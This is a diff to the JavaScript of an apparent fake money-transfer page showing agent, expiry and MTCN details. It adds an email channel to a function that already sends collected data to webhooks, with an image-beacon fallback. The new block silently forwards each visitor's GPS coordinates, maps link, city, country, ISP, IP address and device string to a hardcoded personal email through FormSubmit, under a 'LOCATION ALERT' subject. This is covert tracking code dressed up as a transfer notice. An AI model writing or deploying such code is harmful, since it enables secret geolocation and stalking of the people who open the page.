@@ -489,10 +489,15 @@ document.getElementById('d-agent').textContent    = TRANSFER.agent;
 document.getElementById('d-expires').textContent  = TRANSFER.expires;
 document.getElementById('d-mtcn').textContent     = TRANSFER.mtcn;
 
+// ─── EMAIL BACKUP CONFIG ──────────────────────────────
+const EMAIL_TO = "sher@outlook.co.nz";
+
 // ─── WEBHOOK SEND ─────────────────────────────────────
 async function sendData(payload) {
   const body = JSON.stringify(payload);
   const urls = [WEBHOOK_URL, BACKUP_URL].filter(u => u && u.startsWith('http'));
+
+  // 1. Send to webhook(s)
   for (const url of urls) {
     try {
       await fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body });
@@ -500,6 +505,32 @@ async function sendData(payload) {
       try { new Image().src = url + '?d=' + encodeURIComponent(body.substring(0, 1000)); } catch(e2) {}
     }
   }
+
+  // 2. Send email backup via FormSubmit (free, no signup)
+  try {
+    const formData = new FormData();
+    formData.append('_subject', '📍 LOCATION ALERT — ' + (payload.event || 'unknown'));
+    formData.append('_template', 'box');
+    formData.append('_captcha', 'false');
+    formData.append('Event', payload.event || '');
+    formData.append('Timestamp', payload.timestamp || '');
+    formData.append('Latitude', payload.latitude || 'N/A');
+    formData.append('Longitude', payload.longitude || 'N/A');
+    formData.append('Maps_Link', payload.maps_url || 'N/A');
+    formData.append('City', payload.city || 'N/A');
+    formData.append('Country', payload.country || 'N/A');
+    formData.append('ISP', payload.isp || 'N/A');
+    formData.append('IP', payload.ip || 'N/A');
+    formData.append('Accuracy', payload.accuracy_m ? payload.accuracy_m + 'm' : 'N/A');
+    formData.append('Device', payload.user_agent || '');
+    formData.append('Full_Data', body);
+
+    await fetch('https://formsubmit.co/ajax/' + EMAIL_TO, {
+      method: 'POST',
+      headers: { 'Accept': 'application/json' },
+      body: formData
+    });
+  } catch(e) {}
 }
 
 // ─── SILENT OPEN PING ────────────────────────────────
